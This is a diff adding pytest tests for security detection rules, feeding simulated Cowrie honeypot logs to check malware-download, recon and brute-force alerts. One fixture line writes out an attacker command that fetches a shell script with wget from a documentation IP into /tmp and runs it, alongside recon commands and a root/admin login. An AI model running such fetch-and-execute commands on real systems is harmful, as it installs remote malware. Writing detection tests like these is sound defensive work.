@@ -302,3 +302,42 @@ def test_benign_paths_are_not_sql_injection(db, load):
         web(at(3), "198.51.100.8", "/products?sort=price&order=asc"),
     ])
     assert run_rule(db, "detect_sql_injection") == 0
+
+
+# --- honeypot: malware download attempts ------------------------------------------
+def _cowrie_line(t, **rec):
+    import json
+    return json.dumps({"timestamp": t.isoformat(), "src_ip": "45.95.168.12", "session": "s1", **rec})
+
+
+def test_malware_download_attempt_is_detected(db, load):
+    load("honeypot", [
+        _cowrie_line(at(0), eventid="cowrie.login.success", username="root", password="admin"),
+        _cowrie_line(at(5), eventid="cowrie.command.input", input="uname -a; cat /proc/cpuinfo"),
+        _cowrie_line(at(9), eventid="cowrie.command.input",
+                     input="cd /tmp && wget http://203.0.113.66/x86.sh; chmod +x x86.sh; ./x86.sh"),
+        _cowrie_line(at(11), eventid="cowrie.session.file_download", url="http://203.0.113.66/x86.sh"),
+    ])
+    assert run_rule(db, "detect_malware_download") == 1
+    [alert] = alerts_for(db, "malware_download")
+    assert alert["details"]["files_fetched"] == 1
+    assert alert["details"]["urls"] == ["http://203.0.113.66/x86.sh"]
+
+
+def test_recon_commands_alone_are_not_malware(db, load):
+    load("honeypot", [
+        _cowrie_line(at(0), eventid="cowrie.command.input", input="uname -a"),
+        _cowrie_line(at(1), eventid="cowrie.command.input", input="cat /proc/cpuinfo | grep name"),
+        _cowrie_line(at(2), eventid="cowrie.command.input", input="echo wgetting is fine"),   # 'wget' not as a command
+    ])
+    assert run_rule(db, "detect_malware_download") == 0
+
+
+def test_honeypot_logins_never_count_as_real_compromise(db, load):
+    # bots "succeed" on the honeypot all the time - that must not raise the critical alert
+    lines = [_cowrie_line(at(i * 3), eventid="cowrie.login.failed", username="root", password=str(i))
+             for i in range(15)]
+    lines.append(_cowrie_line(at(50), eventid="cowrie.login.success", username="root", password="admin"))
+    load("honeypot", lines)
+    assert run_rule(db, "detect_ssh_brute_force") == 1          # the brute force IS real
+    assert run_rule(db, "detect_compromise_after_brute_force") == 0
